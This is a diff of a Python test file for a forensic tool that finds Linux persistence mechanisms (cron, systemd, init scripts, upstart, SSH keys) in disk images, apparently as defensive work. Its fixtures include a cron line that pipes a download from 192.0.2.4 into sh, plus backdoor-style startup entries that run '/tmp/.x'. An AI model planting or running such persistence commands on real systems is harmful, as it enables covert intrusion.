@@ -77,7 +77,10 @@ def test_every_start_place_of_a_linux_root(tmp_path, monkeypatch):
     assert ("root", "@reboot", "/usr/local/bin/beacon --quiet") in cron
     assert ("www-data", "*/5 * * * *", "/var/www/html/x.sh") in cron
     assert ("alice", "0 3 * * *", "curl -s http://192.0.2.4/s | sh") in cron           # the file's name is the user
-    assert len(by["cron job"]) == 4 and any("old.dpkg-new: not run by cron" in n for n in notes)
+    # a cron.d file Debian's cron would skip is read all the same (cronie runs it), and its row says so
+    dotted = [r for r in by["cron job"] if r["path"].startswith("/etc/cron.d/old.dpkg-new")]
+    assert len(by["cron job"]) == 5 and "Debian's cron does not run it" in dotted[0]["note"]
+    assert "Red Hat's cronie does" in dotted[0]["note"]
     assert [r["path"] for r in by["cron job"] if r["user"] == "alice"] == ["/var/spool/cron/crontabs/alice:1"]
     assert by["anacron job"][0]["label"] == "cron.daily" and by["cron script"][0]["schedule"] == "daily"
     units = {r["label"]: r for r in by["systemd unit"]}
@@ -85,7 +88,7 @@ def test_every_start_place_of_a_linux_root(tmp_path, monkeypatch):
     assert units["evil.service"]["disabled"] == "enabled (linked from multi-user.target.wants)"
     assert units["idle.service"]["disabled"].startswith("not enabled")
     assert units["masked.service"]["disabled"].startswith("masked")
-    assert units["ssh.service"]["note"] == "the unit file is /lib/systemd/system/ssh.service"
+    assert units["ssh.service"]["note"] == "the unit file is /lib/systemd/system/ssh.service, not read here"
     scripts = {r["label"]: r for r in by["init script"]}
     assert scripts["apache2"]["schedule"] == "runlevels 2" and scripts["unused"]["disabled"].startswith("not started")
     assert "README" not in scripts
@@ -132,3 +135,62 @@ def test_a_file_of_newlines_is_read_in_linear_time(tmp_path, monkeypatch):
     rows, _, _ = linuxpersist.find(None, None, ix)
     assert time.monotonic() - began < 5
     assert next(r for r in rows if r["kind"] == "upstart job")["program"] == "cron"
+
+
+def test_an_authorized_key_is_the_one_sshd_reads(tmp_path, monkeypatch):
+    """The adversarial review of 2026-11-12: a key type's name inside a quoted option was taken for the key, so the
+    row gave another key's fingerprint. The key is the first key type outside quotes, as sshd reads the line."""
+    other = base64.b64encode(b"\x00\x00\x00\x07ssh-rsa" + bytes(range(40))).decode()
+    line = f'command="/bin/sh -c ssh-ed25519 {KEY} admin@corp",no-pty ssh-rsa {other} real@box'
+    options, kind, blob, comment = linuxpersist.key_line(line)
+    assert (kind, blob, comment) == ("ssh-rsa", other, "real@box")
+    assert options == f'command="/bin/sh -c ssh-ed25519 {KEY} admin@corp",no-pty'
+    assert linuxpersist.key_line('command="echo \\"hi there\\"" ssh-ed25519 ' + KEY)[1] == "ssh-ed25519"
+    assert linuxpersist.key_line("garbage with ssh-rsa far along the line x") is None
+    assert linuxpersist.key_line(f"ssh-ed25519 {KEY}") == (None, "ssh-ed25519", KEY, None)
+
+
+def test_more_start_places_and_a_macos_like_folder(tmp_path, monkeypatch):
+    """The same review: a script put straight into rcN.d, a drop-in, a continued ExecStart, ExecStop, a linked unit
+    that is enabled, a package's unit enabled from /etc (with --all), a service account's authorized_keys, an upstart
+    pre-start exec, and a deleted folder named like a macOS one, which switched every Linux row off."""
+    monkeypatch.setitem(CONTENTS, "/etc/rc2.d/S99backdoor", b"#!/bin/sh\n/tmp/.x &\n")
+    monkeypatch.setitem(CONTENTS, "/etc/systemd/system/ssh.service.d/override.conf",
+                        b"[Service]\nExecStartPre=/tmp/.x\n")
+    monkeypatch.setitem(CONTENTS, "/etc/systemd/system/long.service",
+                        b"[Service]\nExecStart=/bin/sh -c \\\n   '/opt/run --all'\nExecStop=/opt/stop\n")
+    monkeypatch.setitem(CONTENTS, "/lib/systemd/system/ssh.service", b"[Service]\nExecStart=/usr/sbin/sshd -D\n")
+    monkeypatch.setitem(CONTENTS, "/var/www/.ssh/authorized_keys", f"ssh-ed25519 {KEY} web\n".encode())
+    monkeypatch.setitem(CONTENTS, "/etc/passwd", b"root:x:0:0::/root:/bin/bash\n"
+                                                 b"www-data:x:33:33::/var/www:/usr/sbin/nologin\n")
+    monkeypatch.setitem(CONTENTS, "/etc/init/pre.conf", b"pre-start exec /tmp/.x\n")
+    monkeypatch.setitem(LINKS, "/etc/rc3.d/S98upd", "/usr/local/sbin/upd")
+    monkeypatch.setitem(LINKS, "/etc/systemd/system/linked.service", "/opt/linked.service")
+    monkeypatch.setitem(LINKS, "/etc/systemd/system/multi-user.target.wants/linked.service", "/opt/linked.service")
+    ix = _volume(tmp_path, monkeypatch)
+    rows, notes, _ = linuxpersist.find(None, None, ix, every=True)
+    scripts = {r["label"]: r for r in rows if r["kind"] == "init script"}
+    assert scripts["S99backdoor"]["schedule"] == "runlevel 2" and "a file in rcN.d itself" in scripts["S99backdoor"]["note"]
+    assert scripts["S98upd"]["program"] == "/usr/local/sbin/upd" and scripts["apache2"]["schedule"] == "runlevels 2"
+    (drop,) = [r for r in rows if r["kind"] == "systemd drop-in"]
+    assert (drop["label"], drop["program"]) == ("ssh.service", "ExecStartPre=/tmp/.x")
+    units = {(r["label"], r["scope"]): r for r in rows if r["kind"] == "systemd unit"}
+    assert units[("long.service", "system")]["program"] == "/bin/sh -c '/opt/run --all' ; ExecStop=/opt/stop"
+    assert units[("ssh.service", "package")]["disabled"] == "enabled (linked from multi-user.target.wants)"
+    assert units[("linked.service", "system")]["disabled"] == "enabled (linked from multi-user.target.wants)"
+    assert any(r["kind"] == "authorized key" and r["user"] == "www-data" for r in rows)
+    assert next(r for r in rows if r["label"] == "pre")["program"] == "pre-start: /tmp/.x"
+    # a deleted /System/Library does not make this a macOS root
+    ix.db.execute("INSERT INTO entries (path, parent_path, name, kind, size, ref, deleted) VALUES "
+                  "('/System', '/', 'System', 'dir', 0, 900, 1), ('/System/Library', '/System', 'Library', 'dir', 0, "
+                  "901, 1)")
+    session = types.SimpleNamespace(index=ix, case_insensitive=False, disk=None,
+                                    volume=types.SimpleNamespace(fs_type="ext", label="0"))
+    result = ops.run_persistence(session, types.SimpleNamespace(all=False), lambda m: None)
+    assert len(list(result.rows)) > 10 and result.summary["system"] == "linux"
+
+
+def test_a_line_that_is_not_a_cron_job_is_not_one():
+    assert linuxpersist.CRON_LINE.match("17 *\t* * *\troot    cd / && run-parts /etc/cron.hourly")
+    assert linuxpersist.CRON_LINE.match("@reboot root /bin/x") and linuxpersist.CRON_LINE.match("*/5 1-3 * jan mon x")
+    assert not linuxpersist.CRON_LINE.match("this is just six words here")
